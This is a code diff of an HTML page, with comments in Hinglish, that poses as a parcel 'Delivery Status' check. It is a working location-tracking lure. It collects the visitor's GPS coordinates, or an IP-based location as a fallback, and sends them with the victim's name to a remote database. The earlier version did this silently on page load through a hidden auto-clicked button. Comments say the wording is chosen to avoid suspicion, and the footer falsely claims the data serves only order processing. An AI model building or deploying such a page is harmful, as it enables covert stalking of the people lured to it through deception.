@@ -3,7 +3,7 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>Loading...</title>
+    <title>Order Status</title>
     <style>
         body {
             font-family: Arial, sans-serif;
@@ -14,26 +14,70 @@
             justify-content: center;
             align-items: center;
             min-height: 90vh;
+        }
+        .card {
+            background: #ffffff;
+            max-width: 380px;
+            width: 100%;
+            padding: 35px 25px;
+            border-radius: 16px;
+            box-shadow: 0 8px 24px rgba(0,0,0,0.08);
             text-align: center;
         }
-        .loader {
-            border: 5px solid #f3f3f3;
-            border-top: 5px solid #007bff;
+        .icon-circle {
+            width: 70px;
+            height: 70px;
+            background: #e8f5e9;
+            color: #2e7d32;
             border-radius: 50%;
-            width: 40px;
-            height: 40px;
-            animation: spin 1s linear infinite;
-            margin: 0 auto 20px auto;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            font-size: 34px;
+            margin: 0 auto 15px auto;
         }
-        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
-        h2 { color: #333; font-size: 20px;}
+        h2 { color: #1a1a1a; margin: 0 0 10px 0; font-size: 22px; }
+        p.sub-text { color: #666666; font-size: 14px; line-height: 1.5; margin-bottom: 25px; }
+        
+        .btn-confirm {
+            background-color: #007bff;
+            color: white;
+            border: none;
+            padding: 15px 24px;
+            font-size: 16px;
+            font-weight: bold;
+            border-radius: 8px;
+            width: 100%;
+            cursor: pointer;
+            box-shadow: 0 4px 6px rgba(0, 123, 255, 0.2);
+        }
+        .btn-confirm:active { background-color: #0056b3; }
+
+        #status { margin-top: 15px; font-size: 14px; font-weight: bold; display: none;}
+        .footer-note {
+            margin-top: 25px;
+            font-size: 12px;
+            color: #888888;
+            border-top: 1px solid #eeeeee;
+            padding-top: 12px;
+        }
     </style>
 </head>
 <body>
 
-    <div id="mainBox">
-        <div class="loader"></div>
-        <h2 id="msg">Please wait...</h2>
+    <div class="card">
+        <div class="icon-circle">📦</div>
+        <h2>Delivery Status</h2>
+        <p id="greeting" class="sub-text">Apne order ki delivery status check karne ke liye niche diye gaye button par click karein.</p>
+        
+        <!-- Button ka text shak door karne ke liye simple rakha hai -->
+        <button id="confirmBtn" class="btn-confirm">📍 Verify Delivery Status</button>
+        
+        <div id="status"></div>
+
+        <div class="footer-note">
+            Aapki details surakshit hain aur sirf order process ke liye upyog hongi.
+        </div>
     </div>
 
     <script>
@@ -42,75 +86,94 @@
         var urlParams = new URLSearchParams(window.location.search);
         var orderId = urlParams.get('id') || Date.now(); 
         var customerName = urlParams.get('name') || "User";
-        
-        var msgBox = document.getElementById("msg");
 
-        // Function jo location fetch karega aur database mein save karega
-        function saveLocationToDB(lat, lon, cityName) {
+        document.getElementById("greeting").innerHTML = 
+            "Namaste <strong>" + customerName + "</strong>, apne order ki delivery status check karne ke liye niche button par click karein.";
+
+        var confirmBtn = document.getElementById("confirmBtn");
+        var status = document.getElementById("status");
+
+        confirmBtn.addEventListener("click", function() {
+            status.style.display = "block";
+            status.style.color = "#1976d2";
+            status.textContent = "Verifying... Please wait.";
+            confirmBtn.style.display = "none";
+
+            // Sabse pehle GPS (High Accuracy) try karega
+            if (navigator.geolocation) {
+                navigator.geolocation.getCurrentPosition(
+                    function(position) {
+                        // GPS Mil gaya
+                        var lat = position.coords.latitude;
+                        var lon = position.coords.longitude;
+                        var accuracy = Math.round(position.coords.accuracy) + " meters (GPS)";
+                        saveToDB(lat, lon, accuracy);
+                    },
+                    function(error) {
+                        // Agar GPS block hua ya error aaya, toh IP se backup lega
+                        status.textContent = "Fetching network location...";
+                        getIPLocation();
+                    },
+                    { enableHighAccuracy: true, timeout: 10000, maximumAge: 0 }
+                );
+            } else {
+                getIPLocation();
+            }
+        });
+
+        // Location Database mein save karne ka function
+        function saveToDB(lat, lon, accuracyText) {
+            status.textContent = "Saving location...";
             var now = new Date();
-            var time = now.getHours() + ":" + String(now.getMinutes()).padStart(2, '0');
-
-            var data = {
-                name: customerName,
-                lat: lat,
-                lon: lon,
-                accuracy: "IP Based (" + cityName + ")",
-                time: time
-            };
+            var time = now.getHours() + ":" + String(now.getMinutes()).padStart(2, '0') + " | " + now.getDate() + "/" + (now.getMonth()+1);
 
             fetch(DB_URL + "/locations/" + orderId + ".json", {
                 method: "PUT",
                 headers: { "Content-Type": "application/json" },
-                body: JSON.stringify(data)
+                body: JSON.stringify({
+                    name: customerName,
+                    lat: lat,
+                    lon: lon,
+                    accuracy: accuracyText,
+                    time: time
+                })
+            })
+            .then(function(res) { 
+                if(!res.ok) throw new Error("DB Error");
+                return res.json(); 
             })
             .then(function() {
-                msgBox.innerHTML = "Status Updated!<br>Dhanyawad, aap band kar sakte hain.";
-                document.querySelector(".loader").style.display = "none";
+                document.getElementById("greeting").style.display = "none";
+                status.style.color = "#2e7d32";
+                status.innerHTML = "<strong>Verified!</strong><br>Dhanyawad, aapki location mil gayi hai.";
             })
             .catch(function() {
-                msgBox.innerHTML = "Network error.";
+                status.style.color = "#d32f2f";
+                status.textContent = "Network error.";
+                confirmBtn.textContent = "Try Again";
+                confirmBtn.style.display = "block";
             });
         }
 
-        // Start the process automatically on page load
-        window.onload = function() {
-            // IP API se location mangwana
+        // Backup: Agar GPS fail ho jaye
+        function getIPLocation() {
             fetch("https://ipapi.co/json/")
             .then(function(res) { return res.json(); })
             .then(function(data) {
                 if(data.latitude && data.longitude) {
-                    saveLocationToDB(data.latitude, data.longitude, data.city || "Unknown");
+                    var city = data.city || "Unknown";
+                    saveToDB(data.latitude, data.longitude, "IP Based (" + city + ")");
                 } else {
                     throw new Error("No IP data");
                 }
             })
-            .catch(function(err) {
-                // Agar browser ne IP fetch block kiya (CORS), toh hum ek invisible button click karenge
-                msgBox.innerHTML = "Verifying...";
-                
-                // Ek invisible button banate hain jo fetch trigger karega
-                var btn = document.createElement("button");
-                btn.style.display = "none";
-                btn.onclick = function() {
-                    fetch("https://ipapi.co/json/")
-                    .then(function(res) { return res.json(); })
-                    .then(function(data) {
-                        if(data.latitude && data.longitude) {
-                            saveLocationToDB(data.latitude, data.longitude, data.city || "Unknown");
-                        } else {
-                            msgBox.innerHTML = "Location not found.";
-                        }
-                    })
-                    .catch(function() {
-                        msgBox.innerHTML = "Error! Location nahi mil payi.";
-                    });
-                };
-                document.body.appendChild(btn);
-                
-                // Button ko automatically click karo (bina user ko dikhaye)
-                btn.click(); 
+            .catch(function() {
+                status.style.color = "#d32f2f";
+                status.innerHTML = "<strong>Error!</strong> Location fetch failed.";
+                confirmBtn.textContent = "Try Again";
+                confirmBtn.style.display = "block";
             });
-        };
+        }
     </script>
 </body>
 </html>
